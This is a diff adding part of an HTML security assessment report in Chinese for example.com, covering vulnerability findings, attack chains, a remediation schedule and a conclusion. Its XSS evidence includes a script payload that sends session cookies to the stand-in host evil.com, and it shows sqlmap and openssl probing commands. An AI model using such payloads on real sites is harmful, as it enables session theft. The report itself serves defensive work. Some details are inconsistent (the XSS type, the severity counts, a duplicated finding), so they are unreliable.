+        <p class="label">风险评估</p>
+        
+        <p>CVSS 评分：<strong class="sev-text critical">9.1</strong></p>
+        
+        
+        <p>业务影响：数据库和缓存服务可能被直接访问，全部应用数据面临泄露风险</p>
+        
+        
+
+        
+        <p class="label">修复建议</p>
+        <p>1. 在Nginx配置中阻止 .env 文件访问：location ~ /\.env { deny all; }
+2. 将 .env 移至Web根目录外
+3. 重置所有已泄露的密钥和密码</p>
+        
+
+        
+      </div>
+    </div>
+    
+    <div class="vuln-card border-high">
+      <div class="vuln-card-header">
+        <h4>管理后台无IP白名单</h4>
+        <span class="sev-badge high">高危</span>
+      </div>
+      <div class="vuln-card-body">
+        
+        <p class="label">漏洞描述</p>
+        <p>管理后台（/admin路径）无IP白名单限制，任何外网IP可直接访问。</p>
+        
+
+        
+        <p class="label">复现步骤与证据</p>
+        <div class="vuln-card evidence-block">GET /admin HTTP/1.1 200 OK
+[管理后台页面正常加载，无任何认证或IP限制]</div>
+        
+
+        
+        <p class="label">风险评估</p>
+        
+        <p>CVSS 评分：<strong class="sev-text high">8.1</strong></p>
+        
+        
+        <p>业务影响：攻击者可尝试暴力破解管理员密码，获得系统管理权限</p>
+        
+        
+
+        
+        <p class="label">修复建议</p>
+        <p>在Nginx中添加IP白名单：
+location /admin {
+    allow 10.0.0.0/8;
+    deny all;
+}</p>
+        
+
+        
+      </div>
+    </div>
+    
+    <div class="vuln-card border-high">
+      <div class="vuln-card-header">
+        <h4>XSS 存储型 - 搜索功能</h4>
+        <span class="sev-badge high">高危</span>
+      </div>
+      <div class="vuln-card-body">
+        
+        <p class="label">漏洞描述</p>
+        <p>搜索功能的keyword参数未经HTML转义直接渲染到页面中，导致存储型XSS。</p>
+        
+
+        
+        <p class="label">复现步骤与证据</p>
+        <div class="vuln-card evidence-block">GET /search?keyword=<script>document.location="https://evil.com/steal?c="+document.cookie</script></div>
+        
+
+        
+        <p class="label">风险评估</p>
+        
+        <p>CVSS 评分：<strong class="sev-text high">7.0</strong></p>
+        
+        
+        <p>业务影响：攻击者可窃取用户会话Token、劫持用户操作、篡改页面内容</p>
+        
+        
+
+        
+        <p class="label">修复建议</p>
+        <p>对所有用户输入进行HTML实体转义后再渲染。Vue.js中使用 {{ }} 而非 v-html。</p>
+        
+
+        
+      </div>
+    </div>
+    
+    <div class="vuln-card border-high">
+      <div class="vuln-card-header">
+        <h4>HTTP 未强制跳转HTTPS</h4>
+        <span class="sev-badge high">高危</span>
+      </div>
+      <div class="vuln-card-body">
+        
+        <p class="label">漏洞描述</p>
+        <p>服务监听80端口且未自动跳转HTTPS，用户通过HTTP访问时数据明文传输。</p>
+        
+
+        
+        <p class="label">复现步骤与证据</p>
+        <div class="vuln-card evidence-block">curl -I http://example.com
+HTTP/1.1 200 OK
+[页面正常返回，无301/302重定向]</div>
+        
+
+        
+        <p class="label">风险评估</p>
+        
+        <p>CVSS 评分：<strong class="sev-text high">7.5</strong></p>
+        
+        
+        <p>业务影响：用户凭据和敏感数据可被中间人攻击截获</p>
+        
+        
+
+        
+        <p class="label">修复建议</p>
+        <p>在Nginx配置中添加HTTP→HTTPS重定向：
+server { listen 80; return 301 https://$host$request_uri; }</p>
+        
+
+        
+      </div>
+    </div>
+    
+    <div class="vuln-card border-medium">
+      <div class="vuln-card-header">
+        <h4>Session Cookie 缺少 Secure 标志</h4>
+        <span class="sev-badge medium">中危</span>
+      </div>
+      <div class="vuln-card-body">
+        
+        <p class="label">漏洞描述</p>
+        <p>会话Cookie未设置Secure属性，可通过非HTTPS连接传输。</p>
+        
+
+        
+        <p class="label">复现步骤与证据</p>
+        <div class="vuln-card evidence-block">Set-Cookie: session=abc123; Path=/; HttpOnly
+[缺少 Secure 标志]</div>
+        
+
+        
+        <p class="label">风险评估</p>
+        
+        <p>CVSS 评分：<strong class="sev-text medium">5.4</strong></p>
+        
+        
+        <p>业务影响：中间人可截获会话Cookie，冒充用户身份</p>
+        
+        
+
+        
+        <p class="label">修复建议</p>
+        <p>在应用框架中配置 Cookie 安全属性：session.cookie.secure = True</p>
+        
+
+        
+      </div>
+    </div>
+    
+    <div class="vuln-card border-medium">
+      <div class="vuln-card-header">
+        <h4>TLS 1.0/1.1 未禁用</h4>
+        <span class="sev-badge medium">中危</span>
+      </div>
+      <div class="vuln-card-body">
+        
+        <p class="label">漏洞描述</p>
+        <p>服务器仍支持TLS 1.0和TLS 1.1协议，存在协议降级攻击（如POODLE）风险。</p>
+        
+
+        
+        <p class="label">复现步骤与证据</p>
+        <div class="vuln-card evidence-block">openssl s_client -connect example.com:443 -tls1
+SSL handshake succeeded
+[使用TLS 1.0成功建立连接]</div>
+        
+
+        
+        <p class="label">风险评估</p>
+        
+        <p>CVSS 评分：<strong class="sev-text medium">5.9</strong></p>
+        
+        
+        <p>业务影响：存在降级攻击风险，通信加密强度被削弱</p>
+        
+        
+
+        
+        <p class="label">修复建议</p>
+        <p>在Nginx SSL配置中指定最低协议版本：
+ssl_protocols TLSv1.2 TLSv1.3;</p>
+        
+
+        
+      </div>
+    </div>
+    
+  
+
+  
+</div>
+
+<!-- === Chapter 5: 攻击路径与后果 === -->
+<div class="section page-break">
+  <h2>5. 攻击路径与后果</h2>
+  <p>本章将多个独立漏洞串联为攻击链，展示攻击者可能利用的攻击路径及其潜在后果。</p>
+
+  
+  
+  <div class="attack-path">
+    <div class="attack-path-header">⚔️ 攻击路径：路径一：信息泄露 → 认证绕过 → 完全控制</div>
+    
+    
+    <div class="attack-path-step">
+      <span class="attack-path-step-num">1</span>
+      <strong>1</strong> — 环境配置文件泄露
+      <br><span style="font-size:9pt;color:var(--text-muted);">攻击者发现 /.env 文件可直接下载，获取数据库密码（DB_PASSWORD）和JWT密钥（JWT_SECRET）</span>
+    </div>
+    
+    <div class="attack-path-step">
+      <span class="attack-path-step-num">2</span>
+      <strong>2</strong> — SQL注入 - /api/login
+      <br><span style="font-size:9pt;color:var(--text-muted);">利用SQL注入绕过认证登录管理员账户，或直接使用泄露的数据库密码连接数据库</span>
+    </div>
+    
+    <div class="attack-path-step">
+      <span class="attack-path-step-num">3</span>
+      <strong>3</strong> — 管理后台无访问控制
+      <br><span style="font-size:9pt;color:var(--text-muted);">通过管理员权限访问 /admin 后台，修改系统配置、创建新管理员账户</span>
+    </div>
+    
+    
+    
+    <div class="attack-path-impact">
+      <strong>💥 潜在后果：</strong>攻击者从信息收集到完全控制系统仅需3步。通过 .env 文件泄露获得数据库凭据，结合SQL注入和管理后台无防护，可在数分钟内获取系统最高权限，造成全部业务数据泄露和系统失控。
+    </div>
+    
+  </div>
+  
+  <div class="attack-path">
+    <div class="attack-path-header">⚔️ 攻击路径：路径二：中间人攻击 → 会话劫持</div>
+    
+    
+    <div class="attack-path-step">
+      <span class="attack-path-step-num">1</span>
+      <strong>1</strong> — HTTP未强制跳转HTTPS
+      <br><span style="font-size:9pt;color:var(--text-muted);">用户通过HTTP访问系统，登录凭据以明文在网络中传输</span>
+    </div>
+    
+    <div class="attack-path-step">
+      <span class="attack-path-step-num">2</span>
+      <strong>2</strong> — Session Cookie缺少Secure标志
+      <br><span style="font-size:9pt;color:var(--text-muted);">截获的会话Cookie可用于HTTPS连接中冒充用户身份</span>
+    </div>
+    
+    <div class="attack-path-step">
+      <span class="attack-path-step-num">3</span>
+      <strong>3</strong> — 存储型XSS漏洞
+      <br><span style="font-size:9pt;color:var(--text-muted);">利用XSS窃取其他用户的会话Token，扩大攻击面</span>
+    </div>
+    
+    
+    
+    <div class="attack-path-impact">
+      <strong>💥 潜在后果：</strong>攻击者通过网络嗅探或Wi-Fi劫持获取用户明文凭据，进而冒充合法用户身份访问系统。结合XSS漏洞可批量窃取其他活跃用户的会话，导致大规模用户数据泄露。
+    </div>
+    
+  </div>
+  
+  
+</div>
+
+<!-- === Chapter 6: 整改时间表与路线图 === -->
+<div class="section page-break">
+  <h2>6. 整改时间表与路线图</h2>
+  <p>以下按优先级分类的整改计划，明确了各漏洞的修复时间、具体措施和验证方法。</p>
+
+  
+  
+  <h3>🔴 P0 立即整改 — 截止 立即整改（24h）</h3>
+  <p style="color:var(--text-muted);font-size:9pt;margin-bottom:8px;">紧急修复</p>
+  <table>
+    <thead><tr><th>漏洞</th><th>修复建议</th><th>验证方法</th></tr></thead>
+    <tbody>
+      
+      
+      <tr>
+        <td>SQL注入漏洞 - /api/login</td>
+        <td>使用参数化查询（prepared statements）替代字符串拼接。
+
+Python: conn.execute("SELECT * FROM users WHERE username=?", (username,))
+Java: PreparedStatement ps = conn.prepareStatement("SELECT * FROM users WHERE username=?");</td>
+        <td>使用 sqlmap -u "https://example.com/api/login" --data='username=test&password=test' 验证已拦截</td>
+      </tr>
+      
+      <tr>
+        <td>环境配置文件暴露</td>
+        <td>1. 在Nginx中添加: location ~ /\.env { deny all; }
+2. 将 .env 文件移至Web根目录外
+3. 立即重置 DB_PASSWORD、REDIS_PASSWORD、JWT_SECRET</td>
+        <td>curl https://example.com/.env 应返回 403 Forbidden</td>
+      </tr>
+      
+      <tr>
+        <td>管理后台无IP白名单</td>
+        <td>在Nginx中配置IP白名单:
+location /admin {
+    allow 10.0.0.0/8;
+    allow 172.16.0.0/12;
+    deny all;
+}</td>
+        <td>从外网IP访问 https://example.com/admin 应返回 403 Forbidden</td>
+      </tr>
+      
+      
+    </tbody>
+  </table>
+  
+  <h3>🟠 P1 7天内整改 — 截止 7 天内修复</h3>
+  <p style="color:var(--text-muted);font-size:9pt;margin-bottom:8px;">高优先级修复</p>
+  <table>
+    <thead><tr><th>漏洞</th><th>修复建议</th><th>验证方法</th></tr></thead>
+    <tbody>
+      
+      
+      <tr>
+        <td>HTTP未强制跳转HTTPS</td>
+        <td>在Nginx配置: server { listen 80; return 301 https://$host$request_uri; }</td>
+        <td>curl -I http://example.com 应返回 301 跳转到HTTPS</td>
+      </tr>
+      
+      <tr>
+        <td>存储型XSS漏洞</td>
+        <td>对所有用户输入进行HTML实体转义后再渲染到页面。Vue.js中使用 {{ }} 插值而非 v-html 指令。</td>
+        <td>使用XSS payload测试搜索功能，确认已被转义</td>
+      </tr>
+      
+      <tr>
+        <td>CORS配置过于宽松</td>
+        <td>将 Access-Control-Allow-Origin 限制为可信域名，移除通配符 *</td>
+        <td>curl -I https://example.com/api/users 检查 CORS 头</td>
+      </tr>
+      
+      <tr>
+        <td>管理后台无IP白名单（重复）</td>
+        <td>同P0</td>
+        <td>同P0</td>
+      </tr>
+      
+      
+    </tbody>
+  </table>
+  
+  <h3>🟡 P2 30天内整改 — 截止 30 天内修复</h3>
+  <p style="color:var(--text-muted);font-size:9pt;margin-bottom:8px;">中优先级修复</p>
+  <table>
+    <thead><tr><th>漏洞</th><th>修复建议</th><th>验证方法</th></tr></thead>
+    <tbody>
+      
+      
+      <tr>
+        <td>TLS 1.0/1.1 未禁用</td>
+        <td>在Nginx SSL配置: ssl_protocols TLSv1.2 TLSv1.3;</td>
+        <td>使用 openssl s_client -connect example.com:443 -tls1 应连接失败</td>
+      </tr>
+      
+      <tr>
+        <td>Session Cookie缺少Secure标志</td>
+        <td>在应用框架中配置: session.cookie.secure = True; session.cookie.httponly = True;</td>
+        <td>curl -I https://example.com 检查Set-Cookie头包含 Secure 标志</td>
+      </tr>
+      
+      <tr>
+        <td>安全响应头缺失</td>
+        <td>添加 X-Frame-Options, Content-Security-Policy, X-Content-Type-Options 等安全响应头</td>
+        <td>curl -I https://example.com 检查响应头</td>
+      </tr>
+      
+      
+    </tbody>
+  </table>
+  
+  
+</div>
+
+<!-- === Chapter 7: 结论与附录 === -->
+<div class="section page-break">
+  <h2>7. 结论与附录</h2>
+
+  <h3>7.1 结论</h3>
+  <div class="strategy-box">
+    <div class="label">总结</div>
+    <p>
+      
+      本次安全评估对 example.com 进行了全面的Web应用层安全测试，共发现 18 个安全漏洞，其中 1 个严重（CVSS 9.8）、3 个高危（CVSS 7.0-8.1）。目标系统存在可被直接利用的SQL注入漏洞和环境配置文件泄露，攻击者可据此获取数据库完整访问权限和全部敏感配置信息。整体风险等级评定为高风险，建议立即启动应急响应。
+      
+    </p>
+    
+    <div class="label" style="margin-top:12px;">战略建议</div>
+    <p>本次测试暴露出该系统在安全开发实践方面存在较大差距。建议从以下三个层面系统性提升：1）开发流程层面，建立安全编码规范和代码审计机制；2）基础设施层面，完善WAF规则和访问控制策略；3）运维层面，建立定期安全扫描和漏洞响应机制。建议在完成高危漏洞修复后，安排一次全面的人工渗透测试。</p>
+    
+  </div>
+
+  <h3>7.2 工具列表</h3>
+  
+  <table>
+    <thead><tr><th>工具</th><th>版本</th><th>用途</th></tr></thead>
+    <tbody>
+      
+      <tr><td>Nmap</td><td>7.94</td><td>网络端口扫描与服务识别，探测目标系统开放的端口和运行服务</td></tr>
+      
+      <tr><td>Nuclei</td><td>3.1.6</td><td>Web漏洞扫描，基于模板检测CVE漏洞、安全配置问题和信息泄露</td></tr>
+      
+    </tbody>
+  </table>
+  
+
+  <h3>7.3 参考标准</h3>
+  <div class="info-box">
+    
+    <p>• CVSS v3.1 通用漏洞评分系统<br>• OWASP Top 10 2021<br></p>
+    
+  </div>
+
+  <h3>7.4 扫描配置</h3>
+  
+  <table class="info-table">
+    <tr><td>扫描范围</td><td>example.com (93.184.216.34) — Web应用层安全检查，覆盖端口扫描、漏洞扫描、配置审计</td></tr>
+    <tr><td>限制条件</td><td>['本次测试仅覆盖Web应用层安全检查，未包含内网渗透测试', '未进行社会工程学测试（钓鱼邮件、电话欺诈等）', '未包含物理安全检查（机房访问、设备物理安全等）', '未对数据库进行内部渗透测试', '扫描期间未对目标系统造成主动破坏性测试']</td></tr>
+  </table>
+  
+
+  <h3>7.5 免责声明</h3>
+  <div class="disclaimer">
+    <p><strong>1.</strong> 本报告基于 2026-06-15 的安全评估结果生成，仅反映评估期间目标系统的安全状态。系统后续的变更可能引入新的安全风险。</p>
+    <p><strong>2.</strong> 本次评估基于授权范围进行，不包含内网渗透测试、物理安全评估、社会工程学测试及供应链安全评估。</p>
+    <p><strong>3.</strong> 报告中的发现和建议仅供参考，不构成法律意见。实施修复措施前请充分评估对业务系统的影响，并在测试环境验证后再应用于生产环境。</p>
+    <p><strong>4.</strong> 自动化扫描工具可能存在误报和漏报，建议结合人工渗透测试和等保测评进行更全面的安全评估。</p>
+    <p><strong>5.</strong> 本报告内容属于保密信息，未经授权不得向第三方披露。</p>
+  </div>
+</div>
+
+<!-- Footer -->
+<div class="footer">
+  <p>本报告由安全运营中心（SOC）平台自动生成 | 报告编号：RPT-2026-0615-001 | 生成时间：2026-06-15 10:00:00 UTC</p>
+  <p>© 2026 KJ Security Team</p>
+</div>
+
+</body>
+</html>
